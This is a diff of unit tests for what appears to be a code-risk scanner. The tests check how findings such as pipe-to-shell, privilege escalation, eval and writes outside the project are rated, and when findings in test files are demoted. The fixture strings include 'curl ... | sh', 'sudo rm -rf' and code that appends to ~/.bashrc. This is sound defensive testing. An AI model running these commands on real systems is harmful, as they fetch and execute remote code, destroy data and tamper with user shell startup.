@@ -196,12 +196,39 @@ class TestFiles(unittest.TestCase):
         files["Model.js"] += 'var run = "test/model.test.js"\n'
         self.assertEqual(self.eval_findings(self.tree(files)), {("test/model.test.js", "high")})
 
-    def test_only_eval_is_demoted(self):
-        result = self.tree({"test/run.sh": "curl https://x.invalid/a | sh\n", "test/a.test.js": self.EVAL})
+    def test_only_eval_and_write_outside_are_demoted(self):
+        result = self.tree({"test/run.sh": "curl https://x.invalid/a | sh\nsudo rm -rf /x\n", "test/a.test.js": self.EVAL})
         severities = {(f["rule"], f["severity"]) for f in result["findings"] if f["file"].startswith("test/")}
         self.assertIn(("pipe-to-shell", "high"), severities)
+        self.assertIn(("privilege-escalation", "high"), severities)
         self.assertIn(("eval", "medium"), severities)
         self.assertEqual(result["verdict"], "danger")
+
+    WRITE = "(folder / name).symlink_to('/usr/share/omarchy/shell/' + name)\nopen(os.path.expanduser('~/.bashrc'), 'a').write('x')\n"
+
+    def write_findings(self, result):
+        return {(f["file"], f["severity"]) for f in result["findings"] if f["rule"] == "write-outside"}
+
+    def test_a_write_outside_in_an_unreferenced_test_file_is_medium(self):
+        result = self.tree({"tests/bridge_test.py": self.WRITE, "Service.qml": "import QtQuick\nItem {}\n"})
+        self.assertEqual(self.write_findings(result), {("tests/bridge_test.py", "medium")})
+        self.assertEqual(result["verdict"], "caution")
+        self.assertIn("test file", [f for f in result["findings"] if f["rule"] == "write-outside"][0]["title"])
+
+    def test_a_write_outside_outside_a_test_file_stays_high(self):
+        result = self.tree({"tools/check.py": self.WRITE, "tests/a_test.py": self.WRITE})
+        self.assertEqual(self.write_findings(result), {("tools/check.py", "high"), ("tests/a_test.py", "medium")})
+        self.assertEqual(result["verdict"], "danger")
+
+    def test_a_referenced_test_file_keeps_write_outside_high(self):
+        for loader in ('Process { command: ["python3", "tests/bridge_test.py"] }', 'import "../tests"'):
+            result = self.tree({"Service.qml": "import QtQuick\n" + loader + "\n", "tests/bridge_test.py": self.WRITE})
+            self.assertEqual({sev for _, sev in self.write_findings(result)}, {"high"}, loader)
+
+    def test_a_test_file_with_both_rules_demotes_both_when_unreferenced(self):
+        result = self.tree({"test/a_test.py": "eval('1 + 1')\n" + self.WRITE})
+        self.assertEqual({(f["rule"], f["severity"]) for f in result["findings"] if f["file"] == "test/a_test.py" and f["rule"] in ("eval", "write-outside")},
+                         {("eval", "medium"), ("write-outside", "medium")})
 
     def test_what_counts_as_a_test_file(self):
         for yes in ("test/a.js", "tests/unit/a.js", "src/__tests__/a.js", "model.test.js", "a_test.py", "test_a.py", "x.spec.ts"):
